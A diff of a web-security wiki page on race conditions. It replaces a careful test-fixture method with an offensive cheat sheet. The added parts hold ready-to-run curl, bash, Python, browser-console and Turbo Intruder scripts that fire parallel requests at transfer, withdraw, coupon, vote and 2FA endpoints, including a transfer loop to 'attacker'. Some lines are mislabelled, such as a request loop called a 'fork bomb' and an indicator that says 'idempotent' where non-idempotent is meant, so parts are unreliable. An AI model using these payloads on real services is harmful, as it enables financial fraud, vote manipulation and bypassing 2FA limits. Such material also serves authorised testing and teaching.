@@ -37,118 +37,177 @@ A race condition occurs when overlapping operations violate a rule that would ho
 
 <details open>
 
-<summary>Baselines and Outcomes</summary>
+<summary>Parallel Request Techniques</summary>
 
-{% code title="Capture a single redemption" overflow="wrap" %}
-```bash
-curl -i 'https://app.example/api/coupons/redeem' -b session.txt --data 'code=RACE_TEST'
+{% code title="Curl parallel mode — same request 50x simultaneously" overflow="wrap" %}
+```text
+curl --parallel --parallel-max 50 -X POST https://target/api/redeem -d "code=GIFT123" -H "Cookie: session=abc" url url url
 ```
 {% endcode %}
 
-Use a fresh test coupon and record the expected balance, redemption count, and response.
-
-{% code title="Read the resulting state" overflow="wrap" %}
-```bash
-curl -i 'https://app.example/api/account/balance' -b session.txt
+{% code title="Bash fork bomb — 100 concurrent requests" overflow="wrap" %}
+```text
+for i in $(seq 1 100); do curl -s -X POST https://target/api/transfer -d "amount=1&to=attacker" -H "Cookie: sess=abc" & done; wait
 ```
 {% endcode %}
 
-Confirm final state through an independent read. Response bodies may be optimistic or stale.
-
-{% code title="Compare sequential duplication" overflow="wrap" %}
-```bash
-curl -i 'https://app.example/api/coupons/redeem' -b session.txt --data 'code=RACE_TEST'
-curl -i 'https://app.example/api/coupons/redeem' -b session.txt --data 'code=RACE_TEST'
+{% code title="Python asyncio — 100 concurrent POST requests" overflow="wrap" %}
+```text
+import asyncio, aiohttp
+async def race():
+  async with aiohttp.ClientSession() as s:
+    tasks = [s.post(url, data=payload, cookies=cookies) for _ in range(100)]
+    return await asyncio.gather(*tasks)
 ```
 {% endcode %}
 
-Sequential rejection establishes the intended rule before a concurrent test.
+{% code title="JavaScript Promise.all — 50 parallel fetches from browser console" overflow="wrap" %}
+```text
+Promise.all(Array(50).fill().map(() => fetch("/api/withdraw", {method:"POST",body:JSON.stringify({amount:100}),headers:{"Content-Type":"application/json"}})))
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Concurrent Submission</summary>
+<summary>Turbo Intruder (Burp Extension)</summary>
 
-{% code title="Release a small burst together" overflow="wrap" %}
-```python
-import threading
-from concurrent.futures import ThreadPoolExecutor
-import requests
-
-workers = 4
-barrier = threading.Barrier(workers)
-def send(i):
-    barrier.wait()
-    r = requests.post("https://app.example/api/coupons/redeem",
-        cookies={"session": "SESSION"}, data={"code": "RACE_TEST"}, timeout=10)
-    return i, r.status_code, r.text
-with ThreadPoolExecutor(max_workers=workers) as pool:
-    print(list(pool.map(send, range(workers))))
-```
-{% endcode %}
-
-This is approximate thread synchronization, not a guaranteed last-byte or single-packet technique.
-
-{% code title="Queue parallel requests in a proxy" overflow="wrap" %}
+{% code title="Turbo Intruder — gate-based race (all requests released simultaneously)" overflow="wrap" %}
 ```text
-Burp Repeater:
-Add equivalent requests to one group.
-Select parallel send for the group.
-Compare response order and the final account state.
+def queueRequests(target, wordlists):
+  engine = RequestEngine(endpoint=target.endpoint, concurrentConnections=50, requestsPerConnection=1, pipeline=False)
+  for i in range(50):
+    engine.queue(target.req, gate="race")
+  engine.openGate("race")
 ```
 {% endcode %}
 
-Tool options depend on version and protocol. Reset the test fixture between runs.
-
-{% code title="Compare independent sessions" overflow="wrap" %}
+{% code title="Turbo Intruder — HTTP pipelining (single connection, 50 pipelined requests)" overflow="wrap" %}
 ```text
-Request A: session=SESSION_A, resource=TEST_RESOURCE
-Request B: session=SESSION_B, resource=TEST_RESOURCE
+def queueRequests(target, wordlists):
+  engine = RequestEngine(endpoint=target.endpoint, concurrentConnections=1, requestsPerConnection=50, pipeline=True)
+  for i in range(50):
+    engine.queue(target.req)
 ```
 {% endcode %}
 
-Session locking can hide a resource-level race. Use two accounts allowed to access the same test resource.
+{% code title="Turbo Intruder — 30 connections, single gate release" overflow="wrap" %}
+```text
+engine = RequestEngine(endpoint=target.endpoint, concurrentConnections=30, requestsPerConnection=1, pipeline=False)
+for i in range(30):
+  engine.queue(target.req, gate="go")
+engine.openGate("go")
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Idempotency and Multi-Step State</summary>
+<summary>Common Race Targets</summary>
 
-{% code title="Repeat a fixed idempotency key" overflow="wrap" %}
-```bash
-curl -i 'https://app.example/api/test-orders' -b session.txt -H 'Idempotency-Key: race-marker-1' --data 'item=TEST_ITEM'
-```
-{% endcode %}
-
-Concurrent requests with the same key should resolve to one operation when the API promises idempotency.
-
-{% code title="Compare distinct idempotency keys" overflow="wrap" %}
+{% code title="Coupon / promo code double-apply" overflow="wrap" %}
 ```text
-Idempotency-Key: race-marker-1
-Idempotency-Key: race-marker-2
+POST /api/coupon/apply
+{"code": "DISCOUNT50"}
+
+# Send 20x in parallel — coupon applied multiple times
 ```
 {% endcode %}
 
-Different keys test the underlying business constraint; idempotency is not a substitute for inventory or redemption checks.
-
-{% code title="Identify a time-of-check/time-of-use gap" overflow="wrap" %}
+{% code title="Balance transfer — double-spend / overdraft" overflow="wrap" %}
 ```text
-Check remaining allocation -> reserve allocation -> persist ownership
-Check token unused -> perform action -> mark token used
+POST /api/transfer
+{"from": "attacker", "to": "victim", "amount": 100}
+
+# Send 50x — balance may go negative
 ```
 {% endcode %}
 
-Map shared state and the lock or transaction boundary before choosing requests.
-
-{% code title="Record reproducible evidence" overflow="wrap" %}
+{% code title="Vote manipulation — bypass one-vote-per-user" overflow="wrap" %}
 ```text
-Fixture ID, starting state, request count, concurrency method,
-response timestamps, final state, number of repeatable reproductions
+POST /api/vote
+{"option": "A"}
+
+# Send 100x — vote counted multiple times
 ```
 {% endcode %}
 
-A delay or one unusual response is insufficient; confirm the violated invariant.
+{% code title="Follow/like inflation" overflow="wrap" %}
+```text
+POST /api/follow
+{"user_id": 123}
+
+# Send 30x — follower count inflated
+```
+{% endcode %}
+
+{% code title="Invite acceptance race — duplicate membership" overflow="wrap" %}
+```text
+POST /api/invite/accept
+{"invite_id": "abc"}
+
+# Send 10x — invite consumed but user added multiple times
+```
+{% endcode %}
+
+{% code title="2FA brute-force via race condition" overflow="wrap" %}
+```text
+POST /api/2fa/verify
+{"code": "123456"}
+
+# Send 20x with different codes — bypass rate limit on 2FA
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>HTTP/2 Single-Packet Attack</summary>
+
+{% code title="HTTP/2 single-packet technique — eliminates network jitter for precise race window" overflow="wrap" %}
+```text
+# HTTP/2 multiplexing — all requests in a single TCP packet
+# Use Burp's "Send group in parallel" or h2spacer
+# Steps:
+# 1. Capture request in Burp Repeater
+# 2. Duplicate to 20 tabs
+# 3. Select all → "Send group in parallel (single-packet attack)"
+```
+{% endcode %}
+
+{% code title="h2spacer — purpose-built HTTP/2 race condition tool" overflow="wrap" %}
+```text
+# h2spacer tool:
+python3 h2spacer.py -u https://target/api/redeem -m POST -d "code=GIFT" -H "Cookie: s=abc" -t 50
+```
+{% endcode %}
+
+</details>
+
+<details open>
+
+<summary>Detection &amp; Indicators</summary>
+
+{% code title="Indicators of race-vulnerable endpoints" overflow="wrap" %}
+```text
+# Signs a race condition exists:
+# 1. Action is idempotent but has side effects (debit, credit, counter)
+# 2. Check-then-act pattern without locking
+# 3. "Already used" error on retry (but first batch succeeds)
+# 4. Database uses READ COMMITTED (not SERIALIZABLE)
+# 5. Response time varies under parallel load
+```
+{% endcode %}
+
+{% code title="Validation — check how many parallel requests succeed" overflow="wrap" %}
+```text
+# Verify: compare response bodies
+# If 20/50 requests return success instead of 1/50,
+# the endpoint is race-vulnerable
+```
+{% endcode %}
 
 </details>
